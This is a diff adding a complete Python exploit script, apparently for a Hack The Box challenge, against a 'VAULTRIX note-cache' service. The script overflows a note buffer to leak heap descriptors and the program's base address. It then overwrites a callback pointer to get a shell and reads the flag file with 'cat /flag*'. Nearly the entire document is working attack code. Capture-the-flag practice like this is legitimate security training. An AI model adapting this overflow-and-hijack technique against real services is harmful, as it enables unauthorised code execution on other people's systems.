@@ -1,0 +1,117 @@
+#!/usr/bin/env python3
+"""Exploit the live Zigzag service and print its flag (no file writes).
+
+Usage: python3 autopawn.py.txt <HTB-instance-ip> <port>
+Uses only the Python standard library.
+"""
+
+import argparse
+import re
+import socket
+import struct
+import sys
+
+
+pack64 = lambda value: struct.pack("<Q", value)
+unpack64 = lambda value: struct.unpack("<Q", value)[0]
+
+
+class Tube:
+    def __init__(self, host, port):
+        self.sock = socket.create_connection((host, port), timeout=10)
+        self.sock.settimeout(10)
+
+    def recvn(self, size):
+        data = bytearray()
+        while len(data) < size:
+            chunk = self.sock.recv(size - len(data))
+            if not chunk:
+                raise EOFError("service closed the connection")
+            data.extend(chunk)
+        return bytes(data)
+
+    def recvline(self):
+        data = bytearray()
+        while not data.endswith(b"\n"):
+            data.extend(self.recvn(1))
+        return bytes(data)
+
+    def command(self, line, body=b""):
+        self.sock.sendall(line + b"\n" + body)
+
+    def expect_ok(self):
+        response = self.recvline()
+        if response != b"OK\n":
+            raise RuntimeError(f"expected OK, received {response!r}")
+
+    def read_value(self, size):
+        prefix = self.recvn(6)
+        if prefix != b"VALUE ":
+            raise RuntimeError(f"expected VALUE, received {prefix!r}")
+        value = self.recvn(size)
+        if self.recvn(1) != b"\n":
+            raise RuntimeError("missing value terminator")
+        return value
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument("host", help="HTB instance IP")
+    parser.add_argument("port", type=int, help="HTB instance port")
+    args = parser.parse_args()
+
+    tube = Tube(args.host, args.port)
+    greeting = tube.recvline()
+    if b"VAULTRIX note-cache" not in greeting:
+        raise RuntimeError(f"unexpected service greeting: {greeting!r}")
+
+    tube.command(b"PUT 0 24", b"A" * 24)
+    tube.expect_ok()
+    tube.command(b"PUT 1 24", b"B" * 24)
+    tube.expect_ok()
+
+    tube.command(b"GET 0 48")
+    leak0 = tube.read_value(48)
+    tube.command(b"GET 1 48")
+    leak1 = tube.read_value(48)
+
+    data0 = unpack64(leak0[32:40])
+    data1 = unpack64(leak1[32:40])
+    if unpack64(leak0[40:48]) != 24 or unpack64(leak1[40:48]) != 24:
+        raise RuntimeError("unexpected note lengths")
+
+    descriptor1 = data1 + 0x20
+    tube.command(b"PATCH 0 48", b"C" * 32 + pack64(descriptor1) + pack64(24))
+    tube.expect_ok()
+
+    tube.command(b"GET 0 24")
+    victim_data, victim_len, callback = struct.unpack("<QQQ", tube.read_value(24))
+    if (victim_data, victim_len) != (data1, 24):
+        raise RuntimeError("descriptor leak did not match the expected layout")
+
+    pie = callback - 0x14F30
+    print(f"[+] Leaked PIE base: {pie:#x}", file=sys.stderr)
+    tube.command(b"PATCH 0 24", pack64(data1) + pack64(24) + pack64(pie + 0x6B820))
+    tube.expect_ok()
+    tube.command(b"RENDER 1")
+    tube.sock.sendall(b"cat /flag* flag* 2>/dev/null\nexit\n")
+
+    output = bytearray()
+    while True:
+        try:
+            chunk = tube.sock.recv(4096)
+        except socket.timeout:
+            break
+        if not chunk:
+            break
+        output.extend(chunk)
+
+    match = re.search(rb"HTB\{[^}]+\}", output)
+    if not match:
+        sys.stdout.buffer.write(output)
+        raise SystemExit("[-] No HTB flag found in shell output")
+    print(match.group(0).decode())
+
+
+if __name__ == "__main__":
+    main()
